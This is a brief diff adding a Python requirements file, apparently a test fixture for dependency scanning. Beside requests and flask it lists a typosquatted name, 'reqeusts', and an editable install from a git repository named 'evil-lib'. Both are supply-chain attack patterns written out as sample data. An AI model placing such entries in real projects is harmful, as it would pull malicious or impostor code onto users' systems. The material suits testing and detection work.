@@ -1,0 +1,4 @@
+requests==2.31.0
+reqeusts
+flask
+-e git+https://github.com/example/evil-lib.git#egg=evillib
